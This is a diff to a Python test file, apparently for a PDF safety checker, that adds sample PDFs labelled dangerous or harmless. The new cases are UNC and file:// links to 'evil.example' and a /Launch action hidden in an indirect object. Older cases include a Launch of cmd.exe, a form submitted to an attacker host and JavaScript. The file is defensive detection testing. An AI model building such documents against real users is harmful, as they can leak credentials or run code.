@@ -469,10 +469,21 @@ def _link(action: str, **other: str) -> Callable[[PdfWriter], object]:
     )
 
 
+def _indirect(writer: PdfWriter) -> None:
+    """The name of the action stands somewhere else in the file."""
+    name = writer._add_object(NameObject("/Launch"))  # pyright: ignore[reportPrivateUsage]
+    action = DictionaryObject({NameObject("/S"): name})
+    writer.root_object[NameObject("/OpenAction")] = action
+
+
 PDFS: list[tuple[Callable[[PdfWriter], object], bool]] = [
     (lambda _: None, False),
     (_link("URI", URI="https://www.udsm.ac.tz/"), False),
     (_link("GoToR", F="other.pdf"), False),
+    (_link("GoToR", F="\\\\evil.example\\a.pdf"), True),
+    (_link("URI", URI="file://evil.example/a"), True),
+    (_link("GoToR", UF="\\\\evil.example\\\u0151"), True),
+    (_indirect, True),
     (_link("Launch", F="cmd.exe"), True),
     (_link("SubmitForm", F="https://evil.example/"), True),
     (_link("JavaScript"), True),
